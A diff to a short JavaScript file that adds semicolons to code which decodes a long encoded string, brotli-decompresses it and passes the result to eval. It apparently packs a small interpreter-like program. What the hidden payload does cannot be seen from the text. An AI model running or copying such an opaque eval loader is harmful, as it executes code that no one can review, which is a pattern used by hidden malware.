@@ -1,7 +1,7 @@
-RE=/".*?"|[\w.]+|<>|[<>=]=?|[-+*/^&%(),:]/g
-n=0n
+RE=/".*?"|[\w.]+|<>|[<>=]=?|[-+*/^&%(),:]/g;
+n=0n;
 for(c of'6.2d`mgB)BvZ@.[<Vv228_M4o]Dv-H0FG?g2`4Q2dw3X`KqMEhukgA*nmOT;|bo-3VQeC2`?P`S:rk>u+B]YU*9qcD:ClW00ISazSYIniZgj__|P.9RLyZfdu1eeU`z{181jA_}).<]F?P_(3P@m5^wx+g=11()bpL4B>m7cZU;_p8rF+0F)K]<:@zhUR(6*`Ua<bGM6)..k0RMj-{@>5Y^2{/GbU(f>P+.n^H+@y>kD0E@(Y{ycF,2Ew,mtjzBbg/VQb5?ufR-FMo/sB0HDrU>N+?G-W8?M2Ha{0XjeOe8JtMY8yDPQl/+vhOk(?nttAOK1-gRr0uJtwN^F{bTq(^8;bqllzz*i:{|x3e.]k+<`5J<ErsDAhGm*QA<*bOt1KPg|9[(8ifSOdk(Isu}y`[c(aFSI]*j.|b-5q;0F`[9?^4s_:aH3k7-Xc-zFP4D0+Z)jH{WMwhP6-teLLio<Y5kyCR},pF8_83wy@hsKut)OvN-Y*8[PiZ:.Clqct{]yNuptuD,.1q;}DS?k}y4z4KUMd+Aw)F2jS|6S.*5_+n0tXIt3mN/{VhdxJezbf(rd^5*UsSHdj?{2FiB1g_m*8B.(HN;BPKbFDX(8[cXv){Rb{VPh/2mV7o(}N5-V=>*_|>]nrJ>IR`vE>MaY[Z?hqdj/(*WK:8n_b6e?LS=1qdDJgK2tJ,4`0?7HG16B=rK/Mmszz2UL`WqX0nzW4-+P2^*b;v8d;IOC,Z<X8Ue])3MC[wrjO7j0}t_4I-D8o_;@6gsou54[V0sNd+=,5`F=uDVoKvpSJDq^M8av2oFI^mml]NTl[kDMlh*W/vS,+3/UlK@Tk>E`]}AsVg:CS:VOB{wbx]CgjE-d;=ltUGqqFw50y3Ij=5uVJX|TwcXxt_YSnDNk,}XeRMdU|I7>tpN{4`42x]mWFnrE--hi_)IR).{5-I>^05/;K[=yQ[Y9IWI*k:__=HXTBW.|8WZdq7wU:Pn^9]3L},^SZPL8.NPUfNqNGrAUm,8p13FKO)dg:8Okn/x`+y|^k:}/WAJfUt^)4Ot9Va38A7y{3?UN4ER@?}fZB}LxO8Z^KMDi,MGi?D(hq)Egh3nX}nxjeDwD[X`2=BRx(Os}(o01ri>JI85P5y5MDo?>{E}08,,:kKk*9Jgv@}rt-T(ghcJ[xg7rAq?=h[R3/ZJ(paL-vy0y5=v/Ji:>jmCGC9p-L*wxVIs9NhT>dWw[cjg^]5_/[871?:BKCPc6E<VJBJ>0u(yp)irQt;bF)Ojs7w|hvQ3s:t<kpP8*;A(>oxo`Eky29X{sC=(,>esH_5AIV0C{(0Qb1jaOB7X,NMD*vg7vz0eVvbAf)[(kh`rYRec_YcRzOxYMwP6P^v>cQM6i]G;uc_4|(lmjEhmBysK)RrG.Up+kkF@wx]9V|H3^edpcuY4Qd1*/kvS,R2OG4dKT<c[0-pFPNVeLezELK{Pb/QR]Z|FB)h{N*LrI5f@k(gD5=R9dM(GS`K>+*0rkwLp)sS+soXz4KG<Fvc9ZE0^B656NBTgFRXEjr;ttQ>oVV|/ShlVOCdj^9:|Mh[MT_QXWM{:GTBhh6Dbx^sc`h7334w.4E[Mic>E3mjC.UicNC)4kgwgaO6rR>TE(?nY/BuY_)[ygJ{VFSh^u_sG@QdeQJff:p?dJmi6Q71HC|.^muJm(ye9YxA=CTPsV;eg)zb3n+l3LspxuP]/6o,V_c<ud;HM<y3l4F`@VAlH?xmbK(gM8F>c8KnFjp67tRns36sd2)x*9iO9tL+:6sIK.6/=LgN|f5oKVmySKdQvh}p}aVdvL/,Qxx*Sh2^bS[(c7i?6Mtd=I0`_VtlZGF0X,R9i6HEFq;mCf7ChUHWK36gJDIYH@SM.5??:2{.9R4r[l.N/Ad?(,A+K>H2znhxSRz=xN/d..[H0Rs=(6p{l@[EFJI.(DdF8Rb;Vbr@-{/;al(jaE36CB{>ZrWO+3igQ1tl}s*A;5}`-lx6Ik{lb9fiD0g|)e@2BEEE6`k*zrYM1Dknh(2:o^v60g@{nFy{A?/SCT96q7)<.Y4EE[wd2Oj;1ARc}e?k15{EACpb5GIxkV{mWGs^AO<p,KBB`tR{L,loxd_0UWpQ}g2q(^W[4<E;JB^Ko16>d9wnRE3ri.C}z5EQc].SoH*S3+)-]}x/95];lX=oDMTD=wzj1{Ck|Ek5HBcOb;{|85OJ:Q|^f9U,8{;}|/7<q0UXWU^P4n{^B[>3`qxt')
-n=n*85n+BigInt(c.charCodeAt()-40-(c>'\\'))
-z=require('zlib')
-b=Buffer.from(n.toString(16).slice(1),'hex')
-eval(z.brotliDecompressSync(b)+'')
+n=n*85n+BigInt(c.charCodeAt()-40-(c>'\\'));
+z=require('zlib');
+b=Buffer.from(n.toString(16).slice(1),'hex');
+eval(z.brotliDecompressSync(b)+'');
